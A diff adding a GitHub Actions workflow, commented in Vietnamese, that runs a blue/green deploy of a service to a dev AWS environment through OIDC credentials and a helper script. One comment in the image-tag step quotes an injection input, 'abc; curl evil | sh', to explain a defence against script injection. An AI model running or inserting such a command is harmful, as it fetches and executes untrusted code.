@@ -1,0 +1,95 @@
+# =============================================================================
+# deploy-bluegreen.yml — Deploy blue/green ShipFast lên dev (A5)
+# -----------------------------------------------------------------------------
+# Kích hoạt:
+#   - Tự động: workflow "ci" chạy XONG trên main (đã push image <sha7>)
+#   - Bằng tay: Actions → deploy → Run workflow, nhập image_tag (deploy lại bản
+#     cũ = "roll forward", hoặc deploy image build tay để thí nghiệm)
+#
+# Logic nằm ở scripts/bluegreen.sh — workflow chỉ lo: duyệt, credential, gọi script.
+#
+# Credential: job gắn environment dev → sub OIDC = repo:…:environment:dev
+#             → role gha-shipfast-dev-apply. Job ⏸ chờ duyệt trước khi chạy.
+# =============================================================================
+name: deploy
+
+on:
+  # workflow_run chỉ kích hoạt khi file workflow này có trên NHÁNH MẶC ĐỊNH (main)
+  workflow_run:
+    workflows: [ci] # theo `name:` của ci.yml
+    types: [completed]
+    branches: [main]
+  workflow_dispatch:
+    inputs:
+      image_tag:
+        description: "Tag image (git SHA 7 ký tự) đã có trong ECR"
+        required: true
+        type: string
+      bake_seconds:
+        description: "Thời gian ủ mỗi bước (giây, ≥ 180 để alarm kịp kêu)"
+        default: "180"
+        type: string
+      keep_old_minutes:
+        description: "Giữ màu cũ bao lâu trước khi tắt (phút)"
+        default: "15"
+        type: string
+
+permissions:
+  contents: read
+
+# Không bao giờ 2 deploy chạy chồng. Lưu ý: job giữ group này cả trong lúc
+# chờ tắt màu cũ → deploy kế tiếp xếp hàng. Rollback dùng group KHÁC (rollback.yml).
+concurrency:
+  group: deploy-dev
+  cancel-in-progress: false
+
+jobs:
+  deploy:
+    # workflow_run kích hoạt cả khi ci FAIL/cancelled → chỉ deploy khi ci success
+    if: github.event_name == 'workflow_dispatch' || github.event.workflow_run.conclusion == 'success'
+    runs-on: ubuntu-24.04
+    environment: dev
+    timeout-minutes: 60 # chặn job treo; role session cũng chỉ 1h
+    permissions:
+      contents: read
+      id-token: write
+    env:
+      # workflow_run không có inputs → dùng mặc định
+      BAKE_SECONDS: ${{ inputs.bake_seconds || '180' }}
+      KEEP_OLD_MINUTES: ${{ inputs.keep_old_minutes || '15' }}
+    steps:
+      - uses: actions/checkout@v4
+
+      - name: Xác định image tag
+        # Đưa giá trị người dùng nhập qua env, KHÔNG nhúng ${{ }} thẳng vào script
+        # → chống script injection (input "abc; curl evil | sh" chỉ là chuỗi).
+        env:
+          INPUT_TAG: ${{ inputs.image_tag }}
+          RUN_SHA: ${{ github.event.workflow_run.head_sha }} # commit mà ci vừa build
+        run: |
+          if [ -n "$INPUT_TAG" ]; then TAG="$INPUT_TAG"; else TAG="${RUN_SHA::7}"; fi
+          echo "TAG=$TAG" >> "$GITHUB_ENV"
+          echo "Deploy tag: $TAG"
+
+      - uses: aws-actions/configure-aws-credentials@v4
+        with:
+          role-to-assume: ${{ vars.AWS_APPLY_ROLE_ARN }}
+          aws-region: ${{ vars.AWS_REGION }}
+          role-duration-seconds: 3600 # deploy (~15') + giữ màu cũ (15') < 1h
+
+      - name: Trạng thái trước deploy
+        run: scripts/bluegreen.sh status
+
+      - name: Blue/green deploy
+        id: bg # script ghi old_color vào $GITHUB_OUTPUT khi thành công
+        run: scripts/bluegreen.sh deploy "$TAG"
+
+      - name: Trạng thái sau deploy
+        if: always() # chạy cả khi deploy fail (để thấy trạng thái sau rollback)
+        run: scripts/bluegreen.sh status
+
+      - name: Giữ màu cũ rồi tắt
+        if: steps.bg.outputs.old_color != ''
+        env:
+          OLD_COLOR: ${{ steps.bg.outputs.old_color }}
+        run: scripts/bluegreen.sh cleanup "$OLD_COLOR"
